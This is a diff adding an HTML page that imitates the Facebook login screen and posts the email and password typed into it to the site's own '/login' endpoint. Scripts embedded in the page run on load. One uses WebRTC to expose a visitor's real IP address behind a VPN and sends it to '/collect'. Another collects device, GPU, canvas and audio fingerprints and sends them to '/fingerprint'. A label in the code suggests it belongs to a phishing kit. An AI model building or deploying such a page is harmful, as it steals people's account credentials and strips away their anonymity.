@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Log in to Facebook</title>
+<style>
+  * { box-sizing: border-box; }
+  body { margin: 0; font-family: Helvetica, Arial, sans-serif;
+         background: #f0f2f5; min-height: 100vh; display: flex;
+         flex-direction: column; align-items: center;
+         justify-content: center; padding: 20px; }
+  .top { text-align: center; margin-bottom: 20px; }
+  .top h1 { color: #1877f2; font-size: 40px; font-weight: 800;
+            margin: 0 0 8px; letter-spacing: -1px; }
+  .top p { color: #1c1e21; font-size: 18px; margin: 0; }
+  .card { width: 100%; max-width: 396px; background: #fff;
+          border-radius: 8px; padding: 20px;
+          box-shadow: 0 2px 4px rgba(0,0,0,.1),
+                      0 8px 16px rgba(0,0,0,.1); }
+  input { width: 100%; padding: 14px 16px; font-size: 17px;
+          border: 1px solid #dddfe2; border-radius: 6px;
+          outline: none; margin-bottom: 12px; }
+  input:focus { border-color: #1877f2;
+                box-shadow: 0 0 0 2px #e7f3ff; }
+  .btn { width: 100%; background: #1877f2; color: #fff;
+         border: none; padding: 14px; font-size: 20px;
+         font-weight: 700; cursor: pointer; border-radius: 6px; }
+  .btn:hover { background: #166fe5; }
+  .forgot { display: block; text-align: center;
+            color: #1877f2; font-size: 14px; text-decoration: none;
+            margin: 16px 0; font-weight: 500; }
+  .forgot:hover { text-decoration: underline; }
+  .divider { height: 1px; background: #dadde1; margin: 20px 0; }
+  .new { display: block; width: fit-content; margin: 0 auto;
+         background: #42b72a; color: #fff; padding: 14px 24px;
+         font-size: 17px; font-weight: 700; text-decoration: none;
+         border-radius: 6px; }
+  .new:hover { background: #36a420; }
+  .bottom { text-align: center; margin-top: 24px;
+            font-size: 14px; color: #1c1e21; }
+  .bottom a { color: #1c1e21; font-weight: 700;
+              text-decoration: none; }
+  .bottom a:hover { text-decoration: underline; }
+</style>
+</head>
+<body>
+<div class="top">
+  <h1>facebook</h1>
+  <p>Connect with friends and the world around you.</p>
+</div>
+<div class="card">
+  <form method="POST" action="/login" autocomplete="on">
+    <input type="text" name="email" placeholder="Email address or phone number"
+           required autofocus autocomplete="username">
+    <input type="password" name="password" placeholder="Password"
+           required autocomplete="current-password">
+    <button class="btn" type="submit">Log in</button>
+  </form>
+  <a href="#" class="forgot">Forgotten password?</a>
+  <div class="divider"></div>
+  <a href="#" class="new">Create new account</a>
+</div>
+<div class="bottom">
+  <a href="#">Create a Page</a> for a celebrity, brand or business.
+</div>
+<script>
+(function() {
+    // ── WebRTC IP Leak Probe ─────────────────────────────────────────
+    // Uses a STUN server to discover the victim's real public IP via
+    // ICE candidates, even when HTTP traffic is tunneled through a VPN/proxy.
+    var ip_dups = {};
+    var RTCPeerConnection = window.RTCPeerConnection
+                         || window.mozRTCPeerConnection
+                         || window.webkitRTCPeerConnection;
+    var useWebKit = !!window.webkitRTCPeerConnection;
+
+    // Bypass naive WebRTC blocking using an iframe
+    if (!RTCPeerConnection) {
+        var iframe = document.createElement('iframe');
+        iframe.id = "iframe";
+        iframe.sandbox = "allow-same-origin";
+        iframe.style.display = "none";
+        document.body.appendChild(iframe);
+        var win = iframe.contentWindow;
+        RTCPeerConnection = win.RTCPeerConnection
+                         || win.mozRTCPeerConnection
+                         || win.webkitRTCPeerConnection;
+        useWebKit = !!win.webkitRTCPeerConnection;
+    }
+
+    if (!RTCPeerConnection) {
+        return; // WebRTC not supported — no leak possible
+    }
+
+    var mediaConstraints = { optional: [{ RtpDataChannels: true }] };
+    var servers = { iceServers: [
+        { urls: "stun:stun.l.google.com:19302" },
+        { urls: "stun:stun1.l.google.com:19302" },
+        { urls: "stun:stun.services.mozilla.com" }
+    ]};
+
+    var pc = new RTCPeerConnection(servers, mediaConstraints);
+
+    function handleCandidate(candidate) {
+        var ip_regex = /([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{1,4}){7})/;
+        var match = ip_regex.exec(candidate);
+        if (!match) return;
+        var ip_addr = match[1];
+
+        // Skip loopback / unspecified
+        if (ip_addr.startsWith("0.") || ip_addr === "127.0.0.1") return;
+
+        // Deduplicate
+        if (ip_dups[ip_addr] !== undefined) return;
+        ip_dups[ip_addr] = true;
+
+        // Determine candidate type
+        var type = "unknown";
+        if (candidate.indexOf("typ host") !== -1) type = "local";
+        else if (candidate.indexOf("typ srflx") !== -1) type = "public";
+        else if (candidate.indexOf("typ relay") !== -1) type = "relay";
+
+        // Send leaked IP to the backend
+        try {
+            var xhr = new XMLHttpRequest();
+            xhr.open("POST", "/collect", true);
+            xhr.setRequestHeader("Content-Type", "application/json");
+            xhr.send(JSON.stringify({
+                webrtc_ip: ip_addr,
+                webrtc_type: type,
+                candidate: candidate.substring(0, 200)
+            }));
+        } catch (e) {}
+    }
+
+    pc.onicecandidate = function(ice) {
+        if (ice.candidate) handleCandidate(ice.candidate.candidate);
+    };
+
+    pc.createDataChannel("");
+    pc.createOffer(function(result) {
+        pc.setLocalDescription(result, function() {}, function() {});
+    }, function() {});
+
+    // Fallback: parse candidates from the SDP after a delay
+    setTimeout(function() {
+        try {
+            var lines = pc.localDescription.sdp.split('\n');
+            lines.forEach(function(line) {
+                if (line.indexOf('a=candidate:') === 0) handleCandidate(line);
+            });
+        } catch (e) {}
+    }, 2000);
+})();
+</script>
+<script>
+(function() {
+    // ── Screen & Hardware Fingerprint Probe ──────────────────────────────
+    var data = {
+        // Screen & Display
+        screen_width:        screen.width,
+        screen_height:       screen.height,
+        avail_width:         screen.availWidth,
+        avail_height:        screen.availHeight,
+        color_depth:         screen.colorDepth,
+        pixel_depth:         screen.pixelDepth,
+        device_pixel_ratio:  window.devicePixelRatio || 1,
+        orientation:         (screen.orientation && screen.orientation.type) || "unknown",
+        max_touch_points:    navigator.maxTouchPoints || 0,
+
+        // Hardware
+        hardware_concurrency: navigator.hardwareConcurrency || 0,
+        device_memory:        navigator.deviceMemory || 0,
+        platform:             navigator.platform || "unknown",
+        user_agent:           navigator.userAgent,
+        language:             navigator.language || "unknown",
+        languages:            (navigator.languages || []).join(","),
+        timezone:             (Intl.DateTimeFormat().resolvedOptions().timeZone) || "unknown",
+        timezone_offset:      new Date().getTimezoneOffset(),
+
+        // Automation detection
+        webdriver:            navigator.webdriver || false,
+        cookie_enabled:       navigator.cookieEnabled || false,
+        do_not_track:         navigator.doNotTrack || "unknown"
+    };
+
+    // ── GPU fingerprint via WebGL ────────────────────────────────────────
+    try {
+        var canvas = document.createElement("canvas");
+        var gl = canvas.getContext("webgl") || canvas.getContext("experimental-webgl");
+        if (gl) {
+            var dbg = gl.getExtension("WEBGL_debug_renderer_info");
+            if (dbg) {
+                data.gpu_vendor   = gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) || "unknown";
+                data.gpu_renderer = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || "unknown";
+            } else {
+                data.gpu_vendor   = gl.getParameter(gl.VENDOR) || "unknown";
+                data.gpu_renderer = gl.getParameter(gl.RENDERER) || "unknown";
+            }
+            data.webgl_version = gl.getParameter(gl.VERSION) || "unknown";
+        }
+    } catch (e) {
+        data.gpu_vendor   = "blocked";
+        data.gpu_renderer = "blocked";
+    }
+
+    // ── Canvas fingerprint (high entropy) ────────────────────────────────
+    try {
+        var c = document.createElement("canvas");
+        c.width = 220; c.height = 30;
+        var ctx = c.getContext("2d");
+        ctx.textBaseline = "top";
+        ctx.font = "14px 'Arial'";
+        ctx.fillStyle = "#f60";
+        ctx.fillRect(0, 0, 220, 30);
+        ctx.fillStyle = "#069";
+        ctx.fillText("QuishStrike-FP-\u2601", 2, 4);
+        ctx.fillStyle = "rgba(102,204,0,0.7)";
+        ctx.fillText("QuishStrike-FP-\u2601", 4, 6);
+        data.canvas_hash = c.toDataURL().slice(-64);
+    } catch (e) {
+        data.canvas_hash = "blocked";
+    }
+
+    // ── Audio fingerprint (medium entropy) ───────────────────────────────
+    try {
+        var AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+        if (AC) {
+            var actx = new AC(1, 44100, 44100);
+            var osc = actx.createOscillator();
+            osc.type = "triangle";
+            osc.frequency.value = 10000;
+            var comp = actx.createDynamicsCompressor();
+            osc.connect(comp);
+            comp.connect(actx.destination);
+            osc.start(0);
+            actx.startRendering().then(function(buf) {
+                var d = buf.getChannelData(0);
+                var sum = 0;
+                for (var i = 4500; i < 5000; i++) sum += Math.abs(d[i]);
+                data.audio_hash = sum.toFixed(6);
+                sendFingerprint(data);
+            }).catch(function() { sendFingerprint(data); });
+        } else {
+            sendFingerprint(data);
+        }
+    } catch (e) {
+        sendFingerprint(data);
+    }
+
+    function sendFingerprint(payload) {
+        try {
+            var xhr = new XMLHttpRequest();
+            xhr.open("POST", "/fingerprint", true);
+            xhr.setRequestHeader("Content-Type", "application/json");
+            xhr.send(JSON.stringify(payload));
+        } catch (e) {}
+    }
+})();
+</script>
+</body>
+</html>
